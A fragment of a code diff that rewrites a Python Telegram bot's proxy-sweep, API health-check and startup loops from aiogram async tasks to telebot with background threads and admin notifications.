         sem = asyncio.Semaphore(15)
         async def _one(p):
-            async with sem:
-                try: return p, await _probe_proxy(p)
-                except Exception: return p, False
-        results = await asyncio.gather(*[_one(p) for p in all_px], return_exceptions=True)
-        alive_list = []; dead = 0
+            async with sem: return p, await _probe_proxy(p)
+        results = await asyncio.gather(*[_one(p) for p in px], return_exceptions=True)
+        alive = []; dead = 0
         for r in results:
             if isinstance(r, tuple):
                 p, ok = r
-                if ok: alive_list.append(p)
-                else: dead += 1
-        with _file_locks[F_PROXY]:
-            _write_lines(F_PROXY, alive_list)
-        msg = panel("🔄 Pʀᴏxʏ Sᴡᴇᴇᴘ Dᴏɴᴇ",
-                    f"◈ Aʟɪᴠᴇ   ▸ {len(alive_list)}\n◈ Dᴇᴀᴅ    ▸ {dead}\n⏱ {ist_now()}")
-        if notify_cid:
-            try: await bot.send_message(notify_cid, msg)
+                if ok: alive.append(p)
+                else:  dead += 1
+        with _flocks[F_PROXY]: _write_lines(F_PROXY, alive)
+        for aid in ADMIN_IDS:
+            try: bot.send_message(aid, panel("🔄 Sᴡᴇᴇᴘ",
+                f"Aʟɪᴠᴇ {len(alive)} · Dᴇᴀᴅ {dead}"), parse_mode="HTML")
             except Exception: pass
-        else:
-            for aid in ADMIN_IDS:
-                try: await bot.send_message(aid, msg)
-                except Exception: pass
-    except Exception as e:
-        log.warning(f"sweep crash: {e}")
+    except Exception as e: log.warning(f"sweep: {e}")
 
-async def _sweep_loop():
+def _bg_loop():
     while True:
-        await asyncio.sleep(PROXY_SWEEP_SECS)
-        try: await _sweep_proxies()
-        except Exception as e: log.warning(f"sweep err: {e}")
+        time.sleep(PROXY_SWEEP_SECS)
+        try: asyncio.run(_sweep())
+        except Exception as e: log.warning(f"bg sweep: {e}")
 
-async def _health_loop():
+def _health_loop():
     while True:
-        await asyncio.sleep(API_HEALTH_SECS)
-        try: await _health_all_apis()
-        except Exception as e: log.warning(f"health err: {e}")
+        time.sleep(600)
+        try: asyncio.run(_health_all())
+        except Exception as e: log.warning(f"bg health: {e}")
 
-# ══════════════════════════════════════════════════════════════════════════════
-# GLOBAL ERROR HANDLER
-# ══════════════════════════════════════════════════════════════════════════════
-@dp.errors()
-async def _on_error(event):
-    try:
-        log.warning(f"handler error: {event.exception}")
-    except Exception: pass
-    return True
-
-# ══════════════════════════════════════════════════════════════════════════════
-# MAIN
-# ══════════════════════════════════════════════════════════════════════════════
-async def main():
-    log.info(f"{BOT_NAME} booting — "
-             f"sites={len(_read_lines(F_SITES))} "
-             f"apis={len(_read_lines(F_APIS))} "
-             f"proxies={len(_read_lines(F_PROXY))}")
-    asyncio.create_task(_sweep_loop())
-    asyncio.create_task(_health_loop())
-    asyncio.create_task(_health_all_apis())
-    try:
-        await dp.start_polling(bot, allowed_updates=dp.resolve_used_update_types(),
-                               skip_updates=True)
-    except TelegramConflictError:
-        log.error("TelegramConflictError — another instance running. Kill the other process.")
-        raise
-
+# ── main ─────────────────────────────────────────────────────────────────────
 if __name__ == "__main__":
-    try:
-        asyncio.run(main())
-    except (KeyboardInterrupt, SystemExit):
-        log.info("shutdown")
+    log.info(f"{BOT_NAME} — sites={len(_read_lines(F_SITES))} apis={len(_read_lines(F_APIS))} proxies={len(_read_lines(F_PROXY))}")
+    threading.Thread(target=_bg_loop, daemon=True).start()
+    threading.Thread(target=_health_loop, daemon=True).start()
+    try: asyncio.run(_health_all())
+    except Exception: pass
+
+    bot.infinity_polling(allowed_updates=telebot.util.update_types,
+                         skip_pending=True, timeout=60, long_polling_timeout=60)
